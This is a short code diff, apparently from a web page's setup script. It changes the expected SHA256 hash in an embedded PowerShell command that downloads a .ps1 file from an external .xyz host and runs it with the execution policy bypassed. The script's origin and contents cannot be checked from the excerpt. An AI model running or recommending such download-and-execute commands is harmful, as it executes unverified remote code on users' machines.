@@ -17,7 +17,7 @@ const wizardCommand = `& {
  $ErrorActionPreference = "Stop"
  $Setup = Join-Path $env:TEMP ("TreasurySetup-" + [guid]::NewGuid() + ".ps1")
  Invoke-WebRequest -UseBasicParsing -Uri "https://treasury.suezcanal.xyz/treasury-setup-center.ps1" -OutFile $Setup
- if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "07fe25f2425b4bc13fc4a795eaea580501c3a2a5f3f12eb6bb5d639a913c4c7b") { throw "Setup Center integrity check failed." }
+ if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "3117effab67ad94afd6b42d7da1cdc9ffc5738ce79dacb893f0d8b780a3d16f6") { throw "Setup Center integrity check failed." }
  & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
 }`;
 window.TreasurySetup=Object.freeze({connectorCommand:installerCommand,agentCommand,wizardCommand});
